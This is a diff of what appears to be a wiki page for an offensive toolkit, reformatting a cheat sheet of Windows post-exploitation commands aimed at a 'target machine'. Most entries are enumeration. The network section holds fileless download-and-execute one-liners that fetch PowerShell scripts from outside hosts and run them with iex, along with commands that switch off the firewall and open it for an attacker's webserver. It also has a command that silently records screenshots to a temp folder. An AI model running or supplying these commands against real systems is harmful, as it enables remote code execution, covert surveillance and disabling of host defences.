@@ -18,7 +18,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|target host enumeration|UserLand|cmd Or powershell|
+|target host enumeration|UserLand|cmd or powershell|
 
     systeminfo|findstr "Host OS Type"
 
@@ -50,7 +50,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Capture screenshots of mouseclicks for 4 seconds (storage: $Env:TMP)|UserLand|cmd Or powershell|
+|Capture screenshots of mouseclicks for 4 seconds (storage: $Env:TMP)|UserLand|cmd or powershell|
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
 
@@ -58,7 +58,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Schedule Tasks|UserLand|cmd Or powershell|
+|List Host Schedule Tasks|UserLand|cmd or powershell|
 
     cmd /c schtasks|findstr "Ready Running"
 
@@ -74,7 +74,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Process(s) Running|UserLand|cmd Or powershell|
+|List Host Process(s) Running|UserLand|cmd or powershell|
 
     cmd /c tasklist /SVC
 
@@ -82,7 +82,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Stop remote process(s)|UserLand|cmd Or powershell|
+|Stop remote process(s)|UserLand|cmd or powershell|
 
     cmd /c Taskkill /F /IM Python.exe
 
@@ -110,93 +110,189 @@
 ### :octocat: NetWork
 
 
-⭕ List established connections 🔑 **Privileges:** UserLand
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List established connections|UserLand|cmd or powershell|
 
     cmd /c netstat -ano|findstr "ESTABLISHED"
 
-⭕ List established connections 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List established connections|UserLand|powershell|
 
     Get-NetTcpConnection -State "Established"|Format-Table -AutoSize
 
-⭕ Start remote firefox browser in sellected url 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Start firefox browser in sellected url|UserLand|cmd or powershell|
 
     cmd /c start firefox.exe https://www.bing.com/search?q=hacking
 
-⭕ Start webserver in current directory 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Start webserver in current directory|UserLand|cmd or powershell|
 
     python -m http.server --bind 192.168.1.72 8080
 
-⭕ Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Download cmdlet to target machine and exec (FileLess)|UserLand|powershell|
  
     iex(iwr("http://192.168.1.72/webserver.ps1"))
 
-⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Download cmdlet to target machine and exec|UserLand|powershell|
 
     iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
 
-⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|LolBin|
+|---|---|---|---|
+|Download cmdlet to target machine and exec (FileLess)|UserLand|powershell|Msxml2.XMLHTTP|
 
     $h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://10.10.14.9:8000/ipw.ps1',$false);$h.send();iex $h.responseText
 
-⭕ List target host Interfaces 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List target host Interfaces|UserLand|powershell|
 
     Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
 
-⭕ Fetch HTML headers 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|LolBin|
+|---|---|---|---|
+|Fetch HTML headers|UserLand|powershell|Curl|
 
     cmd /c curl --head "https://example.com"
 
-⭕ List contents of a remote directory 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|LolBin|
+|---|---|---|---|
+|List contents of remote directory|UserLand|cmd or powershell|Curl|
 
     cmd /c curl --list-only "https://example.com/foo/"
 
-⭕ List Host DNS Entrys 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host DNS Cache Entrys|UserLand|cmd or powershell|
 
     cmd /c ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"
 
-⭕ List Host DNS Entrys 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List Host DNS Cache Entrys|UserLand|powershell|
 
     Get-WmiObject -query "Select * from MSFT_DNSClientCache" -Namespace "root\standardcimv2" -ErrorAction stop|Select-Object Entry,Name,Data|Format-Table -Wrap|Out-String
 
-⭕ List firewall rules 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List firewall rules|UserLand|cmd or powershell|
 
     cmd /c netsh advfirewall show allprofiles
 
-⭕ List firewall rules 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List firewall rules|UserLand|cmd or powershell|
 
     cmd /c netsh advfirewall show currentprofile
 
-⭕ List SMB shares 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|List SMB shares|UserLand|powershell|
 
     Get-SmbShare|Select-Object Name,Path,Description
 
-⭕ Get User Agent 🔑 **Privileges:** UserLand
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Get browser User Agent|UserLand|powershell|
 
     Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue|Select-Object 'User Agent'
 
-⭕ Stop remote firewall 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Stop remote firewall|Administrator|cmd or powershell|
 
     cmd /c netsh advfirewall set allprofiles state off
 
-⭕ Start remote firewall 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Start remote firewall|Administrator|cmd or powershell|
 
     cmd /c netsh advfirewall set allprofiles state on
 
-⭕ Add Rule to firewall 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Add Rule to firewall|Administrator|cmd or powershell|
 
     cmd /c netsh advfirewall firewall add rule name="Mine Webserver" dir=in action=allow protocol=TCP localport=8080
 
-⭕ Add Rule to firewall 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Add Rule to firewall|Administrator|cmd or powershell|
 
     netsh advfirewall firewall add rule name="Mine Webserver" description="venom v1.0.17 - python (SE) webserver" program="$Env:LOCALAPPDATA\Programs\python.exe" dir=in action=allow protocol=TCP enable=yes
 
-⭕ Delete Rule from firewall 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Delete Rule from firewall|Administrator|cmd or powershell|
 
     cmd /c netsh advfirewall firewall delete rule name="Mine Webserver"
 
-⭕ Review firewall rule (Name) 🔑 **Privileges:** Administrator
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Delete Rule from firewall|Administrator|powershell|
+
+    Remove-NetFirewallRule -DisplayName "Mine Webserver"
+
+<br /><br />
+
+|Description|Privileges|Interpreter|
+|---|---|---|
+|Review firewall rule (Name)|Administrator|cmd or powershell|
 
     netsh advfirewall firewall show rule name="Mine Webserver"
+
+<br /><br />
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
